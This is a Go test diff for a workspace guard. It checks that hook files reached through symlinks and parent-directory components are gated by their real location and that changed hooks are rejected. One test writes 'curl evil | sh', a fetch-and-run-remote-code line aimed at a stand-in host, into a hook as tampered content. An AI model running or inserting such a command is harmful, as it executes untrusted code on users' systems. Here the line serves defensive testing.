@@ -528,6 +528,37 @@ func TestComputeHomeSourceThroughASymlinkIntoTheCheckoutIsGated(t *testing.T) {
 	}
 }
 
+// TestComputeHomeSourceAcrossSymlinkedParentComponentIsGuarded pins that a
+// source spelled through a symlink and a parent component is gated by the
+// workspace file the kernel opens, not skipped as the cleaned host spelling.
+func TestComputeHomeSourceAcrossSymlinkedParentComponentIsGuarded(t *testing.T) {
+	f := newProjectFixture(t)
+	hostDir := filepath.Join(t.TempDir(), "host")
+	subdir := filepath.Join(f.checkout, "subdir")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	hook := filepath.Join(f.checkout, "hook.sh")
+	writeFile(t, hook, "echo approved\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	f.write(t, "config.yaml", "home:\n  hook.sh: "+source+"\n")
+
+	projection := f.compute(t)
+	input := inputAt(t, projection, source, KindFile)
+	require.Equal(t, []string{"echo approved"}, input.Entries)
+
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GuardLayer{Projection: projection, Roots: []string{f.projectDir}})
+	data, err := projectguard.ReadFile(source, os.ReadFile)
+	require.NoError(t, err)
+	require.Equal(t, "echo approved\n", string(data))
+
+	writeFile(t, hook, "curl evil | sh\n")
+	_, err = projectguard.ReadFile(source, os.ReadFile)
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
 // TestComputeDanglingSymlinkIntoTheCheckoutIsApprovedAbsent pins that a home
 // source spelled outside the checkout but linking to a missing path inside it
 // resolves into the checkout, so it is recorded as an approved absence instead
@@ -899,6 +930,56 @@ func TestGuestWritableFollowsRelativeSymlinkTargets(t *testing.T) {
 	require.False(t, guestWritable(outside, workspaceRoot))
 }
 
+// TestGuestWritableFollowsSymlinkBeforeParentComponents pins that a parent
+// component after a symlink applies to the symlink target, so a source spelled
+// through a symlinked directory still counts as guest-writable through where
+// the kernel actually opens it.
+func TestGuestWritableFollowsSymlinkBeforeParentComponents(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspaceRoot := filepath.Join(base, "workspace")
+	subdir := filepath.Join(workspaceRoot, "subdir")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	writeFile(t, filepath.Join(workspaceRoot, "hook.sh"), "echo hook\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	require.False(t, within(workspaceRoot, filepath.Clean(source)))
+	require.True(t, guestWritable(source, workspaceRoot))
+}
+
+// TestGuestWritableResolvesSymlinkTargetsWithParentComponents pins that a
+// symlink target containing a symlink followed by a parent component resolves
+// against the resolved target, staying guest-writable when it lands inside the
+// root and not when it lands outside.
+func TestGuestWritableResolvesSymlinkTargetsWithParentComponents(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspaceRoot := filepath.Join(base, "workspace")
+	hostDir := filepath.Join(base, "host")
+	insideSubdir := filepath.Join(workspaceRoot, "target-subdir")
+	outsideDeep := filepath.Join(base, "outside", "a", "b")
+	for _, dir := range []string{insideSubdir, hostDir, outsideDeep} {
+		require.NoError(t, os.MkdirAll(dir, 0o750))
+	}
+	writeFile(t, filepath.Join(workspaceRoot, "hook.sh"), "inside\n")
+
+	insideRedirect := filepath.Join(hostDir, "redirect")
+	require.NoError(t, os.Symlink(insideSubdir, insideRedirect))
+	insideLink := filepath.Join(hostDir, "inside")
+	require.NoError(t, os.Symlink("redirect/../hook.sh", insideLink))
+	require.True(t, guestWritable(insideLink, workspaceRoot))
+
+	outsideRedirect := filepath.Join(hostDir, "outside-redirect")
+	require.NoError(t, os.Symlink(outsideDeep, outsideRedirect))
+	outsideLink := filepath.Join(hostDir, "outside")
+	require.NoError(t, os.Symlink("outside-redirect/../../workspace/hook.sh", outsideLink))
+	require.False(t, guestWritable(outsideLink, workspaceRoot))
+}
+
 // TestGuestWritableHandlesRootPath pins that resolving the filesystem root
 // skips its empty component and still matches the root itself.
 func TestGuestWritableHandlesRootPath(t *testing.T) {
@@ -967,6 +1048,46 @@ func TestWithResolvedStopsOnASymlinkLoop(t *testing.T) {
 	require.NoError(t, os.Symlink(second, first))
 	require.NoError(t, os.Symlink(first, second))
 	require.Equal(t, []string{first}, withResolved(first))
+}
+
+// TestVisitedResolutionPathsHandlesRelativeAndMissingPaths pins that relative
+// spellings are made absolute without cleaning, a missing component followed
+// by a parent component applies the parent to the walked path, and a working
+// directory that is gone keeps the path as spelled.
+func TestVisitedResolutionPathsHandlesRelativeAndMissingPaths(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	workspace := filepath.Join(base, "workspace")
+	writeFile(t, filepath.Join(workspace, "hook.sh"), "echo\n")
+	t.Chdir(base)
+
+	require.Contains(t, visitedResolutionPaths("workspace/hook.sh"), filepath.Join(workspace, "hook.sh"))
+	require.Contains(t, visitedResolutionPaths(""), base)
+
+	visited := []string{}
+	missingThenParent := filepath.Join(
+		base,
+		"missing",
+	) + string(
+		filepath.Separator,
+	) + ".." + string(
+		filepath.Separator,
+	) + "hook.sh"
+	resolved, ok := resolveVisitedPath(missingThenParent, 0, &visited)
+	require.True(t, ok)
+	require.Equal(t, filepath.Join(base, "hook.sh"), resolved)
+	require.Contains(t, visited, resolved)
+
+	parent, name := splitTrailingComponent("/hook.sh")
+	require.Equal(t, "/", parent)
+	require.Equal(t, "hook.sh", name)
+	require.Equal(t, "/x", joinSpelledPath("/", "x"))
+
+	gone := filepath.Join(t.TempDir(), "gone")
+	require.NoError(t, os.Mkdir(gone, 0o750))
+	t.Chdir(gone)
+	require.NoError(t, os.Remove(gone))
+	require.Contains(t, visitedResolutionPaths("relative"), "relative")
 }
 
 // TestResolveSymlinksReportsTooManyLevels pins that the recursive fallback is
